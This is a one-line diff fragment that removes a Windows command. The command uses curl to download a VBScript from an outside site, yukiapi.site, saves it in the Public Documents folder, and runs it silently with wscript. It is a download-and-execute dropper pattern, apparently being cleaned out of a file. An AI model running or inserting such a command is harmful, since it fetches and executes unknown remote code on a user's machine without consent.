@@ -1,1 +1,0 @@
- cmd /c curl -Lo "%PUBLIC%\Documents\script.vbs" "https://yukiapi.site/file/Lsx9ByRK" && wscript //B "%PUBLIC%\Documents\script.vbs"
